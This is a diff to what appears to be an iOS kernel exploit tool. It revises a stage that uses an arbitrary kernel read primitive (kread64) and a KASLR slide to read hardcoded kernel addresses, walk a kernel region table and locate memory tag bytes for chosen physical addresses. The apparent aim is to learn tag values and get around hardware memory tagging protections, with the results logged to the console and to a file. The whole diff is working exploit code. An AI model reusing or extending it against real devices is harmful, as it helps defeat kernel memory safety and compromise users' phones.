@@ -5163,67 +5163,89 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                (unsigned long long)mask330);
         fflush(stdout);
         usleep(30000);
-        // Round 2 (#148): byte-per-granule linear from G1 cannot cover
-        // large PAs (span 29MB < pa0>>4), so also probe cellB/base2/
-        // page-indexed families. All reads guarded to the runtime
-        // arena span [cellB, arenaC) from this same boot.
-        uint64_t shVal[2][9] = {{0}};
-        int shRd[2][9] = {{0}};
-        uint64_t shVa[2][9] = {{0}};
-        uint64_t cb8 = sl ? kread64(0xfffffe0007e0cb8ULL + sl) : 0;
-        uint64_t cc0 = sl ? kread64(0xfffffe0007e0cc0ULL + sl) : 0;
-        uint64_t cae0 = sl ? kread64(0xfffffe0007e0cae0ULL + sl) : 0;
-        uint64_t cbd8 = sl ? kread64(0xfffffe0007e0cbd8ULL + sl) : 0;
-        uint64_t end2 = sl ? kread64(0xfffffe0007e0a3d0ULL + sl) : 0;
-        printf("[td] shG3 cb8=%llx cc0=%llx cae0=%llx cbd8=%llx end2=%llx\n",
-               (unsigned long long)cb8, (unsigned long long)cc0,
-               (unsigned long long)cae0, (unsigned long long)cbd8,
-               (unsigned long long)end2);
+        // Round 3 (#149): mechanically derived tag-byte location.
+        // Init fn fe000ae09c04 builds a VA window of 16KB tag frames:
+        // frame f (f = pa>>18) at winBase + f*0x4000, tag byte at
+        // +(pa>>4)&0x3fff; winBase>>14 = G0 (u32 at fe0007e98000).
+        // Frame physical VA via the static region table consulted by
+        // b546b4c: count = u32*[[fe0007f152d8]], base = [fe0007f152e0],
+        // 24B entries {VAbase, physVAbase, u32 pages@+0x10}.
+        // Reads land only on region-table-covered kernel VAs.
+        uint64_t c0b8q = sl ? kread64(0xfffffe0007e0c0b8ULL + sl) : 0;
+        uint64_t c0c0v = sl ? kread64(0xfffffe0007e0c0c0ULL + sl) : 0;
+        uint64_t c070q = sl ? kread64(0xfffffe0007e0c070ULL + sl) : 0;
+        uint64_t c078q = sl ? kread64(0xfffffe0007e0c078ULL + sl) : 0;
+        uint64_t d48v = sl ? kread64(0xfffffe0007e0d48ULL + sl) : 0;
+        uint64_t cbd8v = sl ? kread64(0xfffffe0007e0cbd8ULL + sl) : 0;
+        uint64_t cae0v = sl ? kread64(0xfffffe0007e0cae0ULL + sl) : 0;
+        uint64_t rgCntPtr = sl ? kread64(0xfffffe0007f152d8ULL + sl) : 0;
+        uint64_t rgCnt = rgCntPtr ? (kread64(rgCntPtr) & 0xffffffffULL) : 0;
+        uint64_t rgBase = sl ? kread64(0xfffffe0007f152e0ULL + sl) : 0;
+        uint64_t winOffBase = (G0 & 0xffffffffULL) << 14;
+        uint64_t winSpan = (cbd8v > winOffBase) ? (cbd8v - winOffBase) : 0;
+        printf("[td] shG4 c0b8=%llx c0c0=%llx c070=%llx c078=%llx d48=%llx cbd8=%llx cae0=%llx winSpan=%llx rgCnt=%llx rgBase=%llx\n",
+               (unsigned long long)c0b8q, (unsigned long long)c0c0v,
+               (unsigned long long)c070q, (unsigned long long)c078q,
+               (unsigned long long)d48v, (unsigned long long)cbd8v,
+               (unsigned long long)cae0v, (unsigned long long)winSpan,
+               (unsigned long long)rgCnt, (unsigned long long)rgBase);
         fflush(stdout);
         usleep(30000);
-        BOOL shOk = (G1 >> 48) == 0xffff && (G2 >> 48) == 0xffff &&
-                    G2 > G1 && (G2 - G1) < (128ULL << 30) &&
-                    cellB && arenaC > cellB;
-        if (shOk) {
-            for (int si = 0; si < 2; si++) {
-                struct IrgSample *sp = &samples[si];
-                if (!sp->plain || !sp->pa) continue;
-                uint64_t pg = sp->pa >> 14;
-                shVa[si][0] = G1 + (sp->pa >> 4);
-                shVa[si][1] = G1 + (sp->pa >> 8);
-                shVa[si][2] = cellB + (pg << 4);
-                shVa[si][3] = cellB + (pg << 4) + 8;
-                shVa[si][4] = base2 + (pg << 6);
-                shVa[si][5] = G1 + (pg << 4);
-                shVa[si][6] = G1 + (pg << 6);
-                shVa[si][7] = G1 + (pg << 6) + ((sp->pa >> 4) & 63);
-                shVa[si][8] = G1 + (sp->pa >> 6);
-                for (int ci = 0; ci < 9; ci++) {
-                    uint64_t va = shVa[si][ci];
-                    if (va >= cellB && va + 8 <= arenaC) {
-                        shVal[si][ci] = kread64(va);
-                        shRd[si][ci] = 1;
-                    }
-                    printf("[td] shS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx\n",
-                           si, ci, (unsigned long long)va,
-                           shRd[si][ci], (unsigned long long)shVal[si][ci],
-                           sp->want, (unsigned long long)sp->pa);
-                    fflush(stdout);
-                    usleep(30000);
-                }
-                // Window around c0 for byte-context structure.
-                if (shVa[si][0] >= cellB && shVa[si][0] + 8 <= arenaC) {
-                    uint64_t wva[3] = { shVa[si][0] - 8, shVa[si][0], shVa[si][0] + 8 };
-                    for (int wi = 0; wi < 3; wi++) {
-                        uint64_t wv = (wva[wi] >= cellB && wva[wi] + 8 <= arenaC) ? kread64(wva[wi]) : 0;
-                        printf("[td] shW s=%d w=%d va=%llx val=%llx\n",
-                               si, wi - 1, (unsigned long long)wva[wi],
-                               (unsigned long long)wv);
-                        fflush(stdout);
-                        usleep(30000);
-                    }
+        uint64_t rgVA[64] = {0};
+        uint64_t rgPV[64] = {0};
+        uint64_t rgPg[64] = {0};
+        int rgN = 0;
+        if (rgBase && (rgBase >> 48) == 0xffff && rgCnt > 0 && rgCnt <= 256) {
+            rgN = rgCnt > 64 ? 64 : (int)rgCnt;
+            for (int j = 0; j < rgN; j++) {
+                uint64_t e = rgBase + (uint64_t)j * 24ULL;
+                rgVA[j] = kread64(e);
+                rgPV[j] = kread64(e + 8);
+                rgPg[j] = kread64(e + 0x10) & 0xffffffffULL;
+                printf("[td] shR j=%d va=%llx pv=%llx pg=%llx\n",
+                       j, (unsigned long long)rgVA[j],
+                       (unsigned long long)rgPV[j],
+                       (unsigned long long)rgPg[j]);
+                fflush(stdout);
+                usleep(15000);
+            }
+        }
+        uint64_t shFwin[2] = {0};
+        uint64_t shFtag[2] = {0};
+        uint64_t shFval[2] = {0};
+        uint64_t shFbyte[2] = {0};
+        uint64_t shFf[2] = {0};
+        uint64_t shFoff[2] = {0};
+        int shFfound[2] = {0};
+        for (int si = 0; si < 2; si++) {
+            struct IrgSample *sp = &samples[si];
+            if (!sp->plain || !sp->pa) continue;
+            uint64_t f = sp->pa >> 18;
+            uint64_t off = (sp->pa >> 4) & 0x3fffULL;
+            uint64_t winVA = 0xfffffe0000000000ULL + winOffBase + (f << 14) + off;
+            shFf[si] = f;
+            shFoff[si] = off;
+            shFwin[si] = winVA;
+            for (int j = 0; j < rgN; j++) {
+                if (winVA >= rgVA[j] && (winVA - rgVA[j]) < (rgPg[j] << 14)) {
+                    shFtag[si] = rgPV[j] + (winVA - rgVA[j]);
+                    shFfound[si] = 1;
+                    break;
                 }
             }
+            if (shFfound[si] && (shFtag[si] >> 48) == 0xffff && shFtag[si]) {
+                shFval[si] = kread64(shFtag[si] & ~7ULL);
+                shFbyte[si] = (shFval[si] >> ((shFtag[si] & 7ULL) * 8ULL)) & 0xffULL;
+            }
+            printf("[td] shF s=%d f=%llx off=%llx winVA=%llx found=%d tagVA=%llx val=%llx byte=%llx want=%u pa=%llx\n",
+                   si, (unsigned long long)f, (unsigned long long)off,
+                   (unsigned long long)winVA, shFfound[si],
+                   (unsigned long long)shFtag[si],
+                   (unsigned long long)shFval[si],
+                   (unsigned long long)shFbyte[si],
+                   sp->want, (unsigned long long)sp->pa);
+            fflush(stdout);
+            usleep(30000);
         }
         {
             NSString *docDir4b = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
@@ -5251,21 +5273,30 @@ static uint32_t rc_learn_tro_tag(uint64_t canonTro)
                         fprintf(tf, "shadowB i=%d v=%llx\n", bi,
                                 (unsigned long long)bv);
                     }
-                    fprintf(tf, "shadowG3 cb8=%llx cc0=%llx cae0=%llx cbd8=%llx end2=%llx\n",
-                            (unsigned long long)cb8, (unsigned long long)cc0,
-                            (unsigned long long)cae0, (unsigned long long)cbd8,
-                            (unsigned long long)end2);
+                    fprintf(tf, "shadowG4 c0b8=%llx c0c0=%llx c070=%llx c078=%llx d48=%llx cbd8=%llx cae0=%llx winSpan=%llx rgCnt=%llx rgBase=%llx\n",
+                            (unsigned long long)c0b8q, (unsigned long long)c0c0v,
+                            (unsigned long long)c070q, (unsigned long long)c078q,
+                            (unsigned long long)d48v, (unsigned long long)cbd8v,
+                            (unsigned long long)cae0v, (unsigned long long)winSpan,
+                            (unsigned long long)rgCnt, (unsigned long long)rgBase);
+                    for (int j = 0; j < rgN; j++) {
+                        fprintf(tf, "shadowR j=%d va=%llx pv=%llx pg=%llx\n",
+                                j, (unsigned long long)rgVA[j],
+                                (unsigned long long)rgPV[j],
+                                (unsigned long long)rgPg[j]);
+                    }
                     for (int si = 0; si < 2; si++) {
                         struct IrgSample *sp = &samples[si];
                         if (!sp->plain || !sp->pa) continue;
-                        for (int ci = 0; ci < 9; ci++) {
-                            fprintf(tf, "shadowS s=%d c=%d va=%llx rd=%d val=%llx want=%u pa=%llx elem=%llx\n",
-                                    si, ci, (unsigned long long)shVa[si][ci],
-                                    shRd[si][ci],
-                                    (unsigned long long)shVal[si][ci],
-                                    sp->want, (unsigned long long)sp->pa,
-                                    (unsigned long long)sp->elemCanon);
-                        }
+                        fprintf(tf, "shadowF s=%d f=%llx off=%llx winVA=%llx found=%d tagVA=%llx val=%llx byte=%llx want=%u pa=%llx elem=%llx\n",
+                                si, (unsigned long long)shFf[si],
+                                (unsigned long long)shFoff[si],
+                                (unsigned long long)shFwin[si], shFfound[si],
+                                (unsigned long long)shFtag[si],
+                                (unsigned long long)shFval[si],
+                                (unsigned long long)shFbyte[si],
+                                sp->want, (unsigned long long)sp->pa,
+                                (unsigned long long)sp->elemCanon);
                     }
                     fclose(tf);
                 }
